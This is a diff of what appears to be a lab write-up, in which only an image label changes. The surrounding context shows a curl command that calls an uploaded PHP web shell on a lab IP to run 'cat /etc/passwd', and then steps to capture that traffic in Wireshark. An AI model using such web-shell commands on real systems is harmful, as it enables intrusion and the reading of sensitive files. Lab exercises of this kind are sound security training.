@@ -12,7 +12,7 @@
 ```
 curl 'http://10.0.5.25/upload/simple-backdoor.php?cmd=cat+/etc/passwd'
 ```
-<img width="703" alt="Deliverable 7a" src="https://user-images.githubusercontent.com/60114072/199260595-5e2f4c24-a0fc-4f34-8e45-506de0a7cb57.png">
+<img width="703" alt="Deliverable 1a" src="https://user-images.githubusercontent.com/60114072/199260595-5e2f4c24-a0fc-4f34-8e45-506de0a7cb57.png">
 * Open wireshark
   * select wg0 and capture using port 80, start the packet capture
   * Go back to terminal and rerun the curl command ```curl 'http://10.0.5.25/upload/simple-backdoor.php?cmd=cat+/etc/passwd'```
